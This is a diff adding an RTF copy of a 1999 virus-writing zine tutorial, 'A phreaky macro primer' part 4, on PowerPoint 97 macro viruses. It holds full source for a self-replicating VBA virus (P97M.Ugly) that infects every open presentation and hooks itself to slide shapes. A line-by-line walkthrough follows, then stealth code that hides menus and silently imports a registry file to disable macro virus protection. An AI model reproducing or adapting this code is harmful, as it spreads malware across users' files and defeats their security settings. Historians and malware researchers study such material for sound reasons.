@@ -1,0 +1,194 @@
+{\rtf1\ansi\ansicpg1252\uc1 \deff0\deflang1033\deflangfe1031{\fonttbl{\f0\froman\fcharset0\fprq2{\*\panose 02020603050405020304}Times New Roman;}{\f2\fmodern\fcharset0\fprq1{\*\panose 02070309020205020404}Courier New;}
+{\f16\froman\fcharset238\fprq2 Times New Roman CE;}{\f17\froman\fcharset204\fprq2 Times New Roman Cyr;}{\f19\froman\fcharset161\fprq2 Times New Roman Greek;}{\f20\froman\fcharset162\fprq2 Times New Roman Tur;}
+{\f21\froman\fcharset186\fprq2 Times New Roman Baltic;}{\f28\fmodern\fcharset238\fprq1 Courier New CE;}{\f29\fmodern\fcharset204\fprq1 Courier New Cyr;}{\f31\fmodern\fcharset161\fprq1 Courier New Greek;}{\f32\fmodern\fcharset162\fprq1 Courier New Tur;}
+{\f33\fmodern\fcharset186\fprq1 Courier New Baltic;}}{\colortbl;\red0\green0\blue0;\red0\green0\blue255;\red0\green255\blue255;\red0\green255\blue0;\red255\green0\blue255;\red255\green0\blue0;\red255\green255\blue0;\red255\green255\blue255;
+\red0\green0\blue128;\red0\green128\blue128;\red0\green128\blue0;\red128\green0\blue128;\red128\green0\blue0;\red128\green128\blue0;\red128\green128\blue128;\red192\green192\blue192;}{\stylesheet{\nowidctlpar\widctlpar\adjustright \fs20\lang1031\cgrid 
+\snext0 Normal;}{\*\cs10 \additive Default Paragraph Font;}}{\info{\author Multivitaminsaft}{\operator Multivitaminsaft}{\creatim\yr2000\mo6\dy27\hr21\min29}{\revtim\yr2000\mo6\dy27\hr21\min30}{\version2}{\edmins0}{\nofpages3}{\nofwords1061}
+{\nofchars6052}{\*\company  }{\nofcharsws7432}{\vern73}}\margl1417\margr1417\margt1417\margb1134 \widowctrl\ftnbj\aenddoc\hyphhotz425\hyphcaps0\viewkind4\viewscale100 \fet0\sectd \linex0\headery709\footery709\colsx709\sectdefaultcl {\*\pnseclvl1
+\pnucrm\pnstart1\pnindent720\pnhang{\pntxta .}}{\*\pnseclvl2\pnucltr\pnstart1\pnindent720\pnhang{\pntxta .}}{\*\pnseclvl3\pndec\pnstart1\pnindent720\pnhang{\pntxta .}}{\*\pnseclvl4\pnlcltr\pnstart1\pnindent720\pnhang{\pntxta )}}{\*\pnseclvl5
+\pndec\pnstart1\pnindent720\pnhang{\pntxtb (}{\pntxta )}}{\*\pnseclvl6\pnlcltr\pnstart1\pnindent720\pnhang{\pntxtb (}{\pntxta )}}{\*\pnseclvl7\pnlcrm\pnstart1\pnindent720\pnhang{\pntxtb (}{\pntxta )}}{\*\pnseclvl8\pnlcltr\pnstart1\pnindent720\pnhang
+{\pntxtb (}{\pntxta )}}{\*\pnseclvl9\pnlcrm\pnstart1\pnindent720\pnhang{\pntxtb (}{\pntxta )}}\pard\plain \nowidctlpar\adjustright \fs20\lang1031\cgrid {\f2\fs16\cf16\lang3079\cgrid0 =-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[}{
+\b\f2\fs16\cf16\lang3079\cgrid0 LineZer0 Network 99}{\f2\fs16\cf16\lang3079\cgrid0 ]=-=
+\par                                                       ?    ?    ?        
+\par                                                         ?  ____  
+\par                                                           /    \\ ?
+\par       }{\b\f2\fs16\cf16\lang3079\cgrid0 A phreaky macro primer v0.1                     }{\f2\fs16\cf16\lang3079\cgrid0 ?  / \\ _  \\  ?
+\par       .by jackie / Metaphase                            ( .}{\b\f2\fs16\cf16\lang3079\cgrid0 o o}{\f2\fs16\cf16\lang3079\cgrid0 .  ) ___
+\par                                                       __/   ^    \\/   \\
+\par                                                      /  \\___o____      \\
+\par =-=[ }{\b\f2\fs16\cf16\lang3079\cgrid0 PowerPoint 97 }{\f2\fs16\cf16\lang3079\cgrid0 ]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=
+\par 
+\par      .Introduction to PowerPoint macros
+\par      .Infection hooks for PowerPoint
+\par      .The PowerPoint module macro
+\par      .Stealth technics for PowerPoint 
+\par 
+\par    [ }{\b\f2\fs16\cf16\lang3079\cgrid0 Music}{\f2\fs16\cf16\lang3079\cgrid0  ]
+\par 
+\par      .Napalm Death .Same
+\par      .Fear Factory .Demanufactore
+\par      .Creed .My Own Prison
+\par 
+\par 
+\par }{\b\f2\fs16\cf16\lang3079\cgrid0 .Introduction to PowerPoint macros
+\par }{\f2\fs16\cf16\lang3079\cgrid0 
+\par     Hi there!  Welcome to the Power  Point part.  First I would like to say
+\par that I don't like Power Point much, so don't expect too much. ;P Ok, PP has
+\par no template where we could get some kind of resisdent features.  So we need
+\par to run direct  action as in Access. Hmm ... I don't know if .ppt  files are
+\par traded a lot so I am not sure if PP macros really spread.
+\par 
+\par     Other than in  Word,  we can't access the  registry directly and as you
+\par will see, some things will change.
+\par 
+\par     If you never  coded anything in VBA  then I recommend you  to read also
+\par the introduction to Word, if you have read the Word part (I hope so) go on.
+\par 
+\par 
+\par }{\b\f2\fs16\cf16\lang3079\cgrid0 .Infection hooks for PowerPoint
+\par }{\f2\fs16\cf16\lang3079\cgrid0 
+\par     Here we have the main  change to all other kind  of macro bugs. PP does
+\par not have any build in hook we could use. So how do we get our virus execut-
+\par ed? The answer is easy,  we hook it to events  concerning the active slide.
+\par I won't explain this here to far, so just check the example below.
+\par 
+\par  Sub AnySubName()
+\par 
+\par  [...VirusCode...]
+\par 
+\par  End Sub
+\par 
+\par     As you see we can use every procedure in a module. We just need to hook
+\par this sub with  the shapes on our slide.  You will see how it's  done in the
+\par next section.
+\par 
+\par 
+\par }{\b\f2\fs16\cf16\lang3079\cgrid0 .The PowerPoint module macro
+\par }{\f2\fs16\cf16\lang3079\cgrid0 
+\par     In this section I will  give you a simple sample how a macro for Power-
+\par Point could look. This one is very basic and was written for this tutorial.
+\par 
+\par }{\i\f2\fs16\cf16\lang3079\cgrid0 ---[ code starts here ]----------------------------------------------------
+\par }{\f2\fs16\cf16\lang3079\cgrid0 
+\par  Sub Ugly()
+\par  On Error Resume Next
+\par  Set host = ActivePresentation.VBProject.VBComponents("ylgu").CodeModule
+\par  vcode = host.Lines(1, host.countoflines)
+\par 
+\par  For Each newhost In Presentations
+\par   If newhost.VBProject.VBComponents(host).Name <> host Then
+\par    newhost.VBProject.VBComponents.Add(1).Name = host
+\par    newhost.VBProject.VBComponents(host).CodeModule.InsertLines 1, vcode
+\par     For Each ShapeHook In newhost.Slides(newhost.Slides.Count).Shapes
+\par      If ShapeHook.ActionSettings(ppMouseOver).Action = 0 Then _
+\par       ShapeHook.ActionSettings(ppMouseOver).Action = ppActionRunMacro: _
+\par        ShapeHook.ActionSettings(ppMouseOver).Run = "Ugly"
+\par     Next
+\par   End If
+\par  Next
+\par 
+\par  If Day(Now()) = 1 Then MsgBox "Have you ever woke up screaming?" & _
+\par  vbCr & "Have you ever woke up alone?", vbInformation, "powerpoint.Ugly"
+\par  End Sub
+\par  'P97M.Ugly
+\par  'Written for 'A phreaky macro primer' by jackie / Metaphase
+\par 
+\par }{\i\f2\fs16\cf16\lang3079\cgrid0 ---[ code ends here ]------------------------------------------------------
+\par }{\f2\fs16\cf16\lang3079\cgrid0 
+\par     What you see here  is a working example  of a macro for PowerPoint.  As
+\par usual I will walk now through the code.
+\par 
+\par ---------------------------------------------------------------------------
+\par Sub Ugly()
+\par ---------------------------------------------------------------------------
+\par 
+\par     This is the sub that is  going to contain our viral code.  You will see
+\par later in code that we are going to hook this sub.
+\par 
+\par ---------------------------------------------------------------------------
+\par On Error Resume Next
+\par Set host = ActivePresentation.VBProject.VBComponents("ylgu").CodeModule
+\par vcode = host.Lines(1, host.countoflines)
+\par ---------------------------------------------------------------------------
+\par 
+\par     First line contains our error handler. You already know it. In the 2nd
+\par line we create an object containing our module. We need it later. After all
+\par we save our viral code into a variable.
+\par 
+\par ---------------------------------------------------------------------------
+\par For Each newhost In Presentations
+\par If newhost.VBProject.VBComponents(host).Name <> host Then
+\par ---------------------------------------------------------------------------
+\par 
+\par     All we  want is to infect  all open presentations.  For this purpose we
+\par create a nice For Each-Next loop.  Then we check if our module does already
+\par exist in the the current presentation.
+\par 
+\par ---------------------------------------------------------------------------
+\par newhost.VBProject.VBComponents.Add(1).Name = host
+\par newhost.VBProject.VBComponents(host).CodeModule.InsertLines 1, vcode
+\par ---------------------------------------------------------------------------
+\par 
+\par     We add a module to the presentation we want to infect and after that we
+\par insert our viral code into the new module.
+\par 
+\par ---------------------------------------------------------------------------
+\par For Each ShapeHook In newhost.Slides(newhost.Slides.Count).Shapes
+\par  If ShapeHook.ActionSettings(ppMouseOver).Action = 0 Then _
+\par   ShapeHook.ActionSettings(ppMouseOver).Action = ppActionRunMacro: _
+\par   ShapeHook.ActionSettings(ppMouseOver).Run = "Ugly"
+\par Next
+\par ---------------------------------------------------------------------------
+\par 
+\par     Here is now the  interesting part, here we hook our  macro with all the
+\par shapes on the infected presentation. First of all a loop for each shape. If
+\par there's no action set on the shape we hook it to our viral subroutine.
+\par 
+\par ---------------------------------------------------------------------------
+\par End If
+\par Next
+\par 
+\par If Day(Now()) = 1 Then MsgBox "Have you ever woke up screaming?" & _
+\par vbCr & "Have you ever woke up alone?", vbInformation, "powerpoint.Ugly"
+\par End Sub
+\par ---------------------------------------------------------------------------
+\par 
+\par     End If and back  to the next presentation.  The code below is a paylaod
+\par as you can see.
+\par 
+\par     As you see, infecting PowerPoint is very easy, but I don't like it. Now
+\par I am gonna say a little about stealth.
+\par 
+\par 
+\par }{\b\f2\fs16\cf16\lang3079\cgrid0 .Stealth technics for PowerPoint 
+\par }{\f2\fs16\cf16\lang3079\cgrid0 
+\par     Stealth in PowerPoint works equal to the stealth in Excel, etc. Here's
+\par shown how.
+\par 
+\par  CommandBars("Tools").Controls(11).Enabled = False
+\par  CommandBars("Tools").Controls(14).Enabled = False
+\par 
+\par     This should disable 2 important menus. To disable the virus protection
+\par of PowerPoint we can use the same trick as we use in Excel.
+\par 
+\par     Open "c:\\power.reg" For Output As 1
+\par     Print #1, "REGEDIT4"
+\par     Print #1, "[HKEY_CURRENT_USER\\Software\\Microsoft\\" _
+\par                 & "Office\\8.0\\PowerPoint\\Options]"
+\par     Print #1, """MacroVirusProtection""=dword:00000000"
+\par     Close 1
+\par 
+\par     Shell "regedit /s c:\\power.reg",vbHide
+\par 
+\par     You see,  the stealth possibilities are very  rare but you can also use
+\par some tricks that I  have explained in the Word section.  I am talking about
+\par the trick were you set new background colours in the VBEditor.
+\par 
+\par 
+\par     I am very sorry that this part is the shittiest of them all,  but must
+\par say that I really don't like PowerPoint. :) Now spotlight on Access 97.
+\par 
+\par                                -End Of Part #4-
+\par 
+\par =-=[}{\b\f2\fs16\cf16\lang3079\cgrid0 EOF}{\f2\fs16\cf16\lang3079\cgrid0 ]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[}{\b\f2\fs16\cf16\lang3079\cgrid0 LineZer0 Network 99}{\f2\fs16\cf16\lang3079\cgrid0 ]=-=
+\par }}
